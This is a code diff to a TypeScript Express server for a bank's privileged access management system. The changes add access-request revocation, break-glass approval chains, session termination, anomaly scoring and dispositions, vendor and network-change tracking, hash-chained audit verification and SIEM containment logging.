+    department: typeof body.department === 'string' ? body.department : 'Core Banking',
     justification,
     ticketReference,
     requestedMinutes,
     accessLevel,
+    approvalChain:
+      asset?.category === 'SWIFT'
+        ? 'SWIFT Security Officer + IS Security'
+        : isBreakGlass
+        ? 'IS Security + Head of IT Ops'
+        : 'System Owner + IS Security',
+    riskLevel,
     status: 'PENDING',
     approver: null,
-    createdAt: new Date().toISOString(),
+    comment: null,
+    isBreakGlass,
+    slaRemainingMins: isBreakGlass ? 10 : 30,
+    createdAt: nowIso(),
     expiresAt: null,
   };
   accessRequests.set(record.id, record);
+  appendAudit(requester, 'ACCESS_REQUESTED', 'ACCESS_REQUEST', record.id, 'NBE / INSA', `Requested ${requestedMinutes}m ${accessLevel} access to ${record.assetName} (${ticketReference}).`);
   res.status(201).json(record);
 });
 
-// AccessRequestController.java: POST /api/v1/access-requests/{id}/decision
 app.post('/api/v1/access-requests/:id/decision', (req: Request, res: Response) => {
   const existing = accessRequests.get(req.params.id);
   if (!existing) {
     res.status(404).json({ error: 'Access request not found' });
     return;
   }
-  const body = req.body ?? {};
-  const decision = typeof body.decision === 'string' ? body.decision.trim() : '';
-  const comment = typeof body.comment === 'string' ? body.comment.trim() : '';
+  const decision = typeof req.body?.decision === 'string' ? req.body.decision.trim().toUpperCase() : '';
+  const comment = typeof req.body?.comment === 'string' ? req.body.comment.trim() : '';
   if (!decision || !comment) {
     res.status(400).json({ error: 'decision and comment are required' });
     return;
   }
 
-  const approver = getSubject(req, 'pam-approver-preview');
+  const approver = getSubject(req, 'sara.approver');
+  if (decision === 'REVOKE') {
+    if (existing.status !== 'APPROVED') {
+      res.status(409).json({ error: 'Only approved grants can be revoked' });
+      return;
+    }
+    existing.status = 'REVOKED';
+    existing.expiresAt = nowIso();
+    existing.comment = comment;
+    appendAudit(approver, 'ACCESS_REVOKED', 'ACCESS_REQUEST', existing.id, 'NBE / INSA', `Revoked active grant for ${existing.requester} on ${existing.assetName}.`);
+    res.json(existing);
+    return;
+  }
+
   if (existing.requester === approver) {
-    res.status(403).json({ error: 'Self-approval prohibited' });
+    res.status(403).json({ error: 'Self-approval prohibited: maker and checker must be distinct identities.' });
     return;
   }
   if (existing.status !== 'PENDING') {
@@ -186,7 +875,7 @@ app.post('/api/v1/access-requests/:id/decision', (req: Request, res: Response) =
     return;
   }
   if (decision !== 'APPROVE' && decision !== 'REJECT') {
-    res.status(400).json({ error: 'decision must be APPROVE or REJECT' });
+    res.status(400).json({ error: 'decision must be APPROVE, REJECT, or REVOKE' });
     return;
   }
 
@@ -195,20 +884,56 @@ app.post('/api/v1/access-requests/:id/decision', (req: Request, res: Response) =
     ...existing,
     status: approved ? 'APPROVED' : 'REJECTED',
     approver,
-    expiresAt: approved
-      ? new Date(Date.now() + existing.requestedMinutes * 60_000).toISOString()
-      : null,
+    comment,
+    slaRemainingMins: 0,
+    expiresAt: approved ? nowIso(existing.requestedMinutes * 60_000) : null,
   };
   accessRequests.set(existing.id, updated);
+  appendAudit(approver, approved ? 'ACCESS_APPROVED' : 'ACCESS_REJECTED', 'ACCESS_REQUEST', updated.id, 'NBE / INSA', `${approved ? 'Approved' : 'Rejected'} ${existing.requester} request for ${existing.assetName}.`);
   res.json(updated);
 });
 
-// intelligence/app/main.py: GET /health (mounted under /api/v1/intelligence/health)
+// Sessions
+app.get('/api/v1/sessions', (_req: Request, res: Response) => {
+  res.json(Array.from(sessions.values()));
+});
+
+app.post('/api/v1/sessions/:id/terminate', (req: Request, res: Response) => {
+  const session = sessions.get(req.params.id);
+  if (!session) {
+    res.status(404).json({ error: 'Session not found' });
+    return;
+  }
+  session.status = 'Terminated';
+  appendAudit(getSubject(req, 'mulu.soc'), 'SESSION_TERMINATED', 'SESSION', session.id, 'ISO 27001 / NBE', `Force-terminated session ${session.id} (${session.user} -> ${session.target}) via gateway.`);
+  res.json(session);
+});
+
+// Intelligence / UEBA / Scorer
 app.get('/api/v1/intelligence/health', (_req: Request, res: Response) => {
   res.json({ status: 'UP', service: 'pam-intelligence' });
 });
 
-// intelligence/app/main.py: POST /v1/score (explainable baseline heuristic)
+app.get('/api/v1/intelligence/behaviors', (_req: Request, res: Response) => {
+  res.json(Array.from(riskBehaviors.values()));
+});
+
+app.post('/api/v1/intelligence/behaviors/:id/disposition', (req: Request, res: Response) => {
+  const record = riskBehaviors.get(req.params.id);
+  if (!record) {
+    res.status(404).json({ error: 'Anomaly record not found' });
+    return;
+  }
+  const next = req.body?.disposition;
+  if (!['OPEN', 'INVESTIGATING', 'MITIGATED'].includes(next)) {
+    res.status(400).json({ error: 'Invalid disposition' });
+    return;
+  }
+  record.disposition = next;
+  appendAudit(getSubject(req, 'mulu.soc'), 'ANOMALY_DISPOSITION', 'UEBA_ALERT', record.id, 'ISO 27001', `Updated anomaly ${record.id} (${record.user}) disposition to ${next}.`);
+  res.json(record);
+});
+
 function handleScore(req: Request, res: Response) {
   const body = req.body ?? {};
   const failedLogins1h = Number(body.failed_logins_1h);
@@ -217,6 +942,7 @@ function handleScore(req: Request, res: Response) {
   const privilegedCommandCount = Number(body.privileged_command_count);
   const newSourceIp = Boolean(body.new_source_ip ?? false);
   const approvedTicket = body.approved_ticket !== undefined ? Boolean(body.approved_ticket) : true;
+  const assetCriticality = typeof body.asset_criticality === 'string' ? body.asset_criticality : 'HIGH';
 
   if (
     !Number.isInteger(failedLogins1h) || failedLogins1h < 0 || failedLogins1h > 10000 ||
@@ -253,6 +979,10 @@ function handleScore(req: Request, res: Response) {
     score += 30;
     reasons.push('No approved change or access ticket');
   }
+  if (assetCriticality === 'CRITICAL') {
+    score += 10;
+    reasons.push('Target classified as CRITICAL banking infrastructure');
+  }
   score = Math.min(score, 100);
   const severity = score >= 80 ? 'CRITICAL' : score >= 60 ? 'HIGH' : score >= 30 ? 'MEDIUM' : 'LOW';
 
@@ -267,6 +997,104 @@ function handleScore(req: Request, res: Response) {
 
 app.post('/api/v1/intelligence/score', handleScore);
 app.post('/v1/score', handleScore);
+
+// Specialized Banking Modules
+app.get('/api/v1/database-activity', (_req: Request, res: Response) => {
+  res.json(databaseActivities);
+});
+
+app.get('/api/v1/network-changes', (_req: Request, res: Response) => {
+  res.json(networkChanges);
+});
+
+app.post('/api/v1/network-changes/:id/decision', (req: Request, res: Response) => {
+  const item = networkChanges.find((n) => n.id === req.params.id);
+  if (!item) {
+    res.status(404).json({ error: 'Network change not found' });
+    return;
+  }
+  const approval = req.body?.approvalStatus;
+  if (!['Approved', 'Unauthorized'].includes(approval)) {
+    res.status(400).json({ error: 'Invalid approvalStatus' });
+    return;
+  }
+  item.approvalStatus = approval;
+  appendAudit(getSubject(req, 'sara.approver'), 'NET_CHANGE_DECISION', 'NETWORK_CHANGE', item.id, 'PCI DSS / NBE', `Marked ${item.device} change (${item.ticketRef}) as ${approval}.`);
+  res.json(item);
+});
+
+app.get('/api/v1/vendors', (_req: Request, res: Response) => {
+  res.json(Array.from(vendors.values()));
+});
+
+app.post('/api/v1/vendors/:id/status', (req: Request, res: Response) => {
+  const vendor = vendors.get(req.params.id);
+  if (!vendor) {
+    res.status(404).json({ error: 'Vendor not found' });
+    return;
+  }
+  const nextStatus = req.body?.status as VendorAccess['status'];
+  if (!['Active', 'Pending', 'Expired', 'Revoked'].includes(nextStatus)) {
+    res.status(400).json({ error: 'Invalid status' });
+    return;
+  }
+  vendor.status = nextStatus;
+  appendAudit(getSubject(req, 'sara.approver'), 'VENDOR_STATUS_CHANGED', 'VENDOR', vendor.id, 'ISO 27001 / NBE', `Updated vendor ${vendor.vendorOrg} status to ${nextStatus}.`);
+  res.json(vendor);
+});
+
+app.get('/api/v1/gateways', (_req: Request, res: Response) => {
+  res.json(gatewayNodes);
+});
+
+// Audit Trail & Hash-Chain Verification
+app.get('/api/v1/audit', (_req: Request, res: Response) => {
+  res.json([...auditLog].reverse());
+});
+
+app.get('/api/v1/audit/verify', (_req: Request, res: Response) => {
+  let valid = true;
+  let brokenAt: number | null = null;
+  for (let i = 0; i < auditLog.length; i += 1) {
+    const entry = auditLog[i];
+    const expectedPrev = i === 0 ? '0'.repeat(64) : auditLog[i - 1].eventHash;
+    const expectedHash = sha256(
+      `${entry.previousHash}|${entry.actor}|${entry.eventType}|${entry.resourceType}|${entry.resourceId}|${entry.summary}|${entry.createdAt}`,
+    );
+    if (entry.previousHash !== expectedPrev || entry.eventHash !== expectedHash) {
+      valid = false;
+      brokenAt = entry.id;
+      break;
+    }
+  }
+  res.json({ valid, totalEvents: auditLog.length, brokenAt, checkedAt: nowIso() });
+});
+
+// SIEM Connectors & Containment Actions
+app.get('/api/v1/siem', (_req: Request, res: Response) => {
+  res.json({ connectors: siemConnectors, containmentLog });
+});
+
+app.post('/api/v1/siem/contain', (req: Request, res: Response) => {
+  const action = typeof req.body?.action === 'string' ? req.body.action.trim() : '';
+  const target = typeof req.body?.target === 'string' ? req.body.target.trim() : '';
+  if (!action || !target) {
+    res.status(400).json({ error: 'action and target are required' });
+    return;
+  }
+  const entry: ContainmentAction = {
+    id: `ca-${crypto.randomUUID().slice(0, 6)}`,
+    action,
+    target,
+    operator: getSubject(req, 'mulu.soc'),
+    incidentRef: `INC-2026-${Math.floor(1000 + Math.random() * 8999)}`,
+    status: action.toLowerCase().includes('disable') ? 'Awaiting Approval' : 'Completed',
+    timestamp: new Date().toTimeString().slice(0, 8),
+  };
+  containmentLog.unshift(entry);
+  appendAudit(entry.operator, 'CONTAINMENT_EXECUTED', 'SIEM_RESPONSE', entry.incidentRef, 'NBE / INSA', `${entry.action} on ${entry.target}.`);
+  res.status(201).json(entry);
+});
 
 async function start() {
   if (IS_PROD && fs.existsSync(FRONTEND_DIST)) {
@@ -291,7 +1119,7 @@ async function start() {
   }
 
   app.listen(PORT, HOST, () => {
-    console.log(`Bank PAM server listening on http://${HOST}:${PORT}`);
+    console.log(`Bank PAM Enterprise server listening on http://${HOST}:${PORT}`);
   });
 }
 
